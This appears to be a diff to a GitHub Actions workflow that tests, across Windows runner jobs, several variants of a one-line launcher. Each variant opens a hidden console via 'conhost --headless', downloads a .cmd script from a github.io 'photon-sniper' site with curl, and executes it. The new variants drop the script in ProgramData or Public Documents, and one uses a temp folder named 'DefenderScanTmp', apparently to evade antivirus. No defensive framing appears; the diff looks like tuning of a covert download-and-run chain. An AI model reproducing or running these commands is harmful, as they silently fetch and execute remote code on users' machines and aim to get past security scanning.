@@ -13,8 +13,8 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        cand: [c5, c6, c7]
-        rep: [1, 2, 3, 4]
+        cand: [e1, e2, e3, e5]
+        rep: [1, 2, 3]
     runs-on: windows-latest
     timeout-minutes: 12
     steps:
@@ -28,9 +28,10 @@ jobs:
           $ProgressPreference = 'SilentlyContinue'
           $site = 'https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/'
           switch ('${{ matrix.cand }}') {
-            'c5' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && "%TEMP%\photon.cmd""' }
-            'c6' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" & call "%TEMP%\photon.cmd""' }
-            'c7' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" & "%TEMP%\photon.cmd""' }
+            'e1' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%ProgramData%\photon.cmd" "' + $site + 's.txt?v=221" && "%ProgramData%\photon.cmd""' }
+            'e2' { $run = 'conhost --headless cmd /c curl -fsSL --retry 2 -o %ProgramData%\photon.cmd ' + $site + 's.txt?v=221 && %ProgramData%\photon.cmd' }
+            'e3' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && "%TEMP%\photon.cmd""'; $env:TEMP = 'C:\DefenderScanTmp\My Temp'; $env:TMP = $env:TEMP; New-Item -ItemType Directory -Force -Path $env:TEMP | Out-Null }
+            'e5' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%PUBLIC%\Documents\photon.cmd" "' + $site + 's.txt?v=221" && "%PUBLIC%\Documents\photon.cmd""' }
           }
           Add-Type -TypeDefinition @"
           using System;
@@ -80,7 +81,7 @@ jobs:
           $base = Snap
           $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
           Remove-Item "$env:LOCALAPPDATA\Programs\Photon Sniper" -Recurse -Force -ErrorAction SilentlyContinue
-          Remove-Item "$env:TEMP\photon.cmd","$env:TEMP\pht.cmd" -Force -ErrorAction SilentlyContinue
+          Remove-Item "$env:TEMP\photon.cmd","$env:TEMP\pht.cmd","C:\ProgramData\photon.cmd","C:\Users\Public\Documents\photon.cmd" -Force -ErrorAction SilentlyContinue
           Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
           $env:PHOTON_NO_STARTUP = '1'
           $env:QUIZ_LOG = "$env:TEMP\photon_cl.log"
